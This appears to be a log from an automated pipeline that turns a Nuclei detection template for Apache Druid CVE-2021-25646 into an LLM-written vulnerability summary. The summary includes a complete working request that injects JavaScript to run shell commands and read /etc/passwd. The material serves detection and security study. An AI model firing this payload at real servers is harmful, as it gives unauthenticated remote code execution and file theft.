@@ -1,0 +1,67 @@
+2026-08-07 16:21:37,106 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/http/cves/2021/CVE-2021-25646.yaml...
+2026-08-07 16:21:51,263 - INFO     - Found CVE ID(s): CVE-2021-25646, CVE-2021-25864
+2026-08-07 16:21:51,482 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 16:21:55,540 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution via Insecure Javascript-based Parsing in Apache Druid (CVE-2021-25646, CWE-732)
+
+**Core Principle / Root Cause**: The vulnerability stems from insecure configuration handling and default lack of authentication/authorization combined with the ability to execute arbitrary Javascript code via the indexing/sampling subsystem. Apache Druid permits input processing configurations (specifically through the data parser specifications) to evaluate embedded JavaScript code, enabling attackers to leverage Java reflection and runtime execution capabilities to achieve Remote Code Execution (RCE) with the privileges of the underlying Druid process.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The attack targets the unauthenticated API endpoint used for data sampling and indexing: `POST /druid/indexer/v1/sampler`.
+- **Payload Structure**: The JSON payload constructs a malicious ingestion spec (`"type":"index"`), configuring a local firehose and leveraging a `javascript` parser format within the `dataSchema`.
+- **Code Execution Vector**: The payload injects a custom JavaScript `function` inside the `parseSpec`. This function utilizes Java's runtime environment (`java.lang.Runtime.getRuntime().exec()`) to execute arbitrary operating system commands (e.g., executing `/bin/sh` to read sensitive system files like `/etc/passwd`).
+- **Data Exfiltration**: The output of the executed command is captured via Java input streams (`java.util.Scanner`), read entirely, and returned embedded within the JSON response fields of the sampler output.
+
+**Detection / Verification Strategy**:
+- Send a crafted HTTP POST request to the `/druid/indexer/v1/sampler` endpoint containing a JSON body configured with a `javascript` parser format.
+- Embed a harmless verification command (such as reading `/etc/passwd` or echoing a distinct string) within the JavaScript execution block using Java runtime wrappers.
+- Verify the response headers indicate `application/json` and the response body contains standard success metrics (`numRowsRead`, `numRowsIndexed`) alongside the output of the executed system command (e.g., matching the regex `root:.*:0:0:`).
+
+**Concrete Example Analysis**:
+The provided Nuclei YAML template demonstrates a functional HTTP request payload designed to exploit CVE-2021-25646:
+
+```yaml
+http:
+  - raw:
+      - |
+        POST /druid/indexer/v1/sampler HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {
+        "type":"index",
+        "spec":{
+           "ioConfig":{
+              "type":"index",
+              "firehose":{
+                 "type":"local",
+                 "baseDir":"/etc",
+                 "filter":"passwd"
+              }
+           },
+           "dataSchema":{
+              "dataSource":"odgjxrrrePz",
+              "parser":{
+                 "parseSpec":{
+                    "format":"javascript",
+                    "timestampSpec":{
+
+                    },
+                    "dimensionsSpec":{
+
+                    },
+                    "function":"function(){var hTVCCerYZ = new java.util.Scanner(java.lang.Runtime.getRuntime().exec(\"/bin/sh`@~-c`@~cat /etc/passwd\".split(\"`@~\")).getInputStream()).useDelimiter(\"\\A\").next();return {timestamp:\"4137368\",OQtGXcxBVQVL: hTVCCerYZ}}",
+                    "":{
+                       "enabled":"true"
+                    }
+                 }
+              }
+           }
+        },
+        "samplerConfig":{
+           "numRows":10
+        }
+        }
+```
+
+* **Why it works**: The Druid server evaluates the provided JavaScript `function` block during the sampling process. Because the JavaScript environment has access to Java classes, it instantiates `java.lang.Runtime` to execute system commands directly on the host OS. The output is captured by the Java `Scanner`, formatted into the return JSON object, and surfaced back to the attacker in the HTTP response body.
